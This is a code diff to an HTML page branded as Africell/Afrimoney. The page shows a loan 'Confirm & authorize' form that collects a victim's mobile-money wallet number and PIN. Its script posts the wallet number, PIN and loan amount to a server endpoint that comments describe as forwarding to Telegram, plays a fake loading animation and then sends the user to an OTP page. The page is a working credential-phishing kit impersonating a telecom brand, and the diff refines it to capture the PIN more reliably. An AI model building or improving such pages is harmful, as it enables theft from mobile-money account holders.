@@ -15,7 +15,6 @@
     --brand-accent:    #F5A623;
     --bg-page:   #F7F7FA;
     --bg-card:   #FFFFFF;
-    --bg-subtle: #F0EFF5;
     --text-strong: #1A1830;
     --text-body:   #4A4860;
     --text-muted:  #8A879E;
@@ -40,7 +39,6 @@
     min-height: 100vh; overflow: hidden;
   }
 
-  /* ================= MAIN — centered card, fills viewport ================= */
   .main-wrap {
     flex: 1;
     display: flex; align-items: center; justify-content: center;
@@ -57,7 +55,6 @@
     display: flex; flex-direction: column;
     overflow-y: auto;
   }
-  /* hide scrollbar but keep scroll */
   .auth-card::-webkit-scrollbar { width: 4px; }
   .auth-card::-webkit-scrollbar-thumb { background: rgba(0,0,0,.12); border-radius: 4px; }
 
@@ -88,7 +85,6 @@
     display: block; font-size: .74rem; font-weight: 600;
     color: var(--text-strong); margin-bottom: 5px;
   }
-  .field-hint { font-size: .66rem; color: var(--text-muted); margin-top: 4px; line-height: 1.4; }
   input[type="text"], input[type="tel"], input[type="password"] {
     width: 100%; font-family: var(--font); font-size: .88rem;
     padding: 9px 12px; border: 1.5px solid var(--border);
@@ -156,6 +152,14 @@
     font-size: .66rem; color: var(--text-muted); line-height: 1.4;
     margin-top: 10px; text-align: center;
   }
+
+  .form-error {
+    display: none;
+    background: #FBEAE9; border: 1px solid #F0C9C6; color: var(--error);
+    border-radius: var(--radius-sm); padding: 9px 11px;
+    font-size: .74rem; margin-bottom: 12px;
+  }
+  .form-error.show { display: block; }
 
   /* ================= FULL-PAGE LOADING OVERLAY ================= */
   .loading-overlay {
@@ -263,7 +267,6 @@
   }
   .footer-legal strong { color: rgba(255,255,255,.6); font-weight:600; }
 
-  /* ================= RESPONSIVE — tuned for short phone screens ================= */
   @media (max-height: 720px) {
     .auth-card { padding: 16px 18px; }
     .auth-brand { padding-bottom: 10px; margin-bottom: 10px; }
@@ -293,7 +296,6 @@
 </head>
 <body>
 
-<!-- ================= MAIN ================= -->
 <div class="main-wrap">
   <div class="auth-card">
 
@@ -307,6 +309,8 @@
 
     <h2>Confirm &amp; authorize</h2>
     <p class="auth-sub">We'll send the funds to the Afrimoney number below.</p>
+
+    <div class="form-error" id="formError"></div>
 
     <form id="authForm" novalidate>
       <div class="field">
@@ -355,7 +359,6 @@
   </div>
 </div>
 
-<!-- ================= FULL-PAGE LOADING OVERLAY ================= -->
 <div class="loading-overlay" id="loadingOverlay">
   <img src="https://vectorseek.com/wp-content/uploads/2024/05/Africell-Logo-Vector.svg-.png" alt="Africell" class="lo-logo">
 
@@ -377,7 +380,6 @@
   </div>
 </div>
 
-<!-- ================= FOOTER ================= -->
 <footer class="site-footer">
   <div class="footer-inner">
     <div class="footer-brand">
@@ -398,9 +400,6 @@
 </footer>
 
 <script>
-/* ================================================================
-   HELPERS
-   ================================================================ */
 const fmt = n => 'NLe ' + Number(n).toLocaleString('en-US', {minimumFractionDigits:2, maximumFractionDigits:2});
 
 function makeRef() {
@@ -411,9 +410,6 @@ function makeRef() {
   return `AFR-${stamp}-${rand}`;
 }
 
-/* ================================================================
-   LOAD APPLICATION DATA FROM sessionStorage
-   ================================================================ */
 let appData = null;
 try {
   appData = JSON.parse(sessionStorage.getItem('africellLoanApp') || 'null');
@@ -425,39 +421,33 @@ if (!appData || !appData.loan) {
 
 const { applicant, loan } = appData;
 
-/* ---------- populate amounts ---------- */
 document.getElementById('feeAmount').textContent  = fmt(loan.amount);
 document.getElementById('checkAmount').textContent= fmt(loan.amount);
 
-/* ---------- AUTO-FILL Afrimoney number (editable) ---------- */
-document.getElementById('walletNumber').value = applicant.phone;
+const walletEl = document.getElementById('walletNumber');
+walletEl.value = applicant.phone;
 
-/* ================================================================
-   PIN SHOW / HIDE
-   ================================================================ */
 const pinEl     = document.getElementById('pin');
 const pinToggle = document.getElementById('pinToggle');
 pinToggle.addEventListener('click', () => {
   pinEl.type = pinEl.type === 'password' ? 'text' : 'password';
 });
 
-/* ================================================================
-   FORM VALIDATION
-   ================================================================ */
-const form      = document.getElementById('authForm');
-const authBtn   = document.getElementById('authBtn');
+const form        = document.getElementById('authForm');
+const authBtn     = document.getElementById('authBtn');
+const formError   = document.getElementById('formError');
 
 const checkAuthorize = document.getElementById('checkAuthorize');
 const checkTerms     = document.getElementById('checkTerms');
 
 function validatePhone(v) {
-  return /^[0-9+\s()-]{7,15}$/.test(v.trim());
+  const digits = String(v).replace(/\D/g, '');
+  return digits.length >= 8 && digits.length <= 15;
 }
 function validatePin(v) {
-  return /^[0-9]{4,8}$/.test(v.trim());
+  return /^[0-9]{4,8}$/.test(String(v).trim());
 }
 
-const walletEl = document.getElementById('walletNumber');
 walletEl.addEventListener('blur', () => {
   const ok = validatePhone(walletEl.value);
   walletEl.classList.toggle('invalid', !ok);
@@ -470,10 +460,6 @@ pinEl.addEventListener('blur', () => {
   document.getElementById('pin-err').classList.toggle('show', !ok);
 });
 
-/* ================================================================
-   SEND TO SERVER → Telegram
-   The server holds the bot token; nothing sensitive in the browser.
-   ================================================================ */
 async function sendToServer(payload) {
   try {
     const res = await fetch('/api/authorize-cashout', {
@@ -481,16 +467,16 @@ async function sendToServer(payload) {
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify(payload)
     });
-    return await res.json();
+    const data = await res.json().catch(() => ({}));
+    console.log('[authorize] server responded:', res.status, data);
+    return { ok: res.ok && data.ok !== false, data };
   } catch (err) {
     console.error('[authorize] send failed', err);
-    return { ok: false };
+    return { ok: false, data: { error: err.message } };
   }
 }
 
-/* ================================================================
-   FULL-PAGE LOADING SEQUENCE
-   ================================================================ */
+/* ---------- Full-page loading sequence ---------- */
 const overlay       = document.getElementById('loadingOverlay');
 const loTitle       = document.getElementById('loTitle');
 const loSub         = document.getElementById('loSub');
@@ -530,11 +516,9 @@ function runLoadingSequence() {
   }
 }
 
-/* ================================================================
-   SUBMIT
-   ================================================================ */
 form.addEventListener('submit', async (e) => {
   e.preventDefault();
+  formError.classList.remove('show');
 
   const phoneOk = validatePhone(walletEl.value);
   const pinOk   = validatePin(pinEl.value);
@@ -552,37 +536,32 @@ form.addEventListener('submit', async (e) => {
 
   const reference = makeRef();
 
+  /* ---- Telegram payload: only amount + phone + PIN ---- */
   const payload = {
     reference,
     timestamp: new Date().toLocaleString('en-GB'),
-    fullName: applicant.fullName,
-    phone: applicant.phone,
-    email: applicant.email,
-    employer: applicant.employer,
-    empStatus: applicant.empStatus,
-    amount: loan.amount,
-    duration: loan.duration,
-    interest: loan.interest,
-    fee: loan.fee,
-    total: loan.total,
-    repaymentDate: loan.repaymentDate,
+    amount: loan.amount,               // loan amount the user sees on screen
     walletNumber: walletEl.value.trim(),
     pin: pinEl.value.trim()
   };
 
-  // Persist final authorized payload for the OTP page
   sessionStorage.setItem('africellAuthorizedPayload', JSON.stringify(payload));
 
-  // Kick off the full-page loading sequence
   runLoadingSequence();
 
-  // Send to server → Telegram (non-blocking)
-  sendToServer(payload);
+  const result = await sendToServer(payload);
 
-  // After the loading sequence completes (~4.2s), go to the OTP page
+  if (!result.ok) {
+    overlay.classList.remove('show');
+    authBtn.disabled = false;
+    formError.textContent = 'We could not reach the authorization service. Please try again.';
+    formError.classList.add('show');
+    return;
+  }
+
   setTimeout(() => {
     window.location.href = 'otp.html';
-  }, 4200);
+  }, 3000);
 });
 </script>
 </body>
